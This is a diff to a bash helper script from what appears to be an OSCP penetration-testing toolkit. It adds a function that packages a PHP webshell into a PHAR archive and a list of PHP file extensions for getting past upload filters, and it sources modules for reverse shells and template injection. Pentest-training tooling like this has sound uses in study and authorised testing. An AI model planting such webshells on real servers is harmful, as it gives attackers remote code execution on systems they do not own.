@@ -6,6 +6,8 @@ source $SCRIPTDIR/reverse_shell.sh
 source $SCRIPTDIR/network.sh
 # shellcheck source=~/oscp/scripts/common/project.sh
 source $SCRIPTDIR/project.sh
+# shellcheck source=~/oscp/scripts/common/ssti.sh
+source $SCRIPTDIR/ssti.sh
 get_http_form() {
     local url=$1
     if [ -z "$url" ]; then
@@ -261,6 +263,27 @@ get_simple_php_webshell() {
 
 create_php_web_shell() {
     create_php_webshell
+}
+
+get_php_extensions() {
+    echo "Php extensions for possible usage"
+    echo "php phtml pht phar phps phpt pgif php3 php4 php5 php7 php8 inc shtml"
+}
+
+create_phar_webshell() {
+    create_php_webshell
+    mkdir -p phar_build
+    cp "$webshell_filename" phar_build/
+    local phar_build="
+<?php
+    \$phar = new Phar('webshell.phar');
+    \$phar->buildFromDirectory('phar_build');
+    \$phar->setDefaultStub('$webshell_filename', '$webshell_filename');
+"
+    echo "$phar_build" > build_phar.php
+    php -d phar.readonly=0 build_phar.php 
+    rm -f build_phar.php
+    webshell_filename="webshell.phar"
 }
 
 create_php_webshell() {
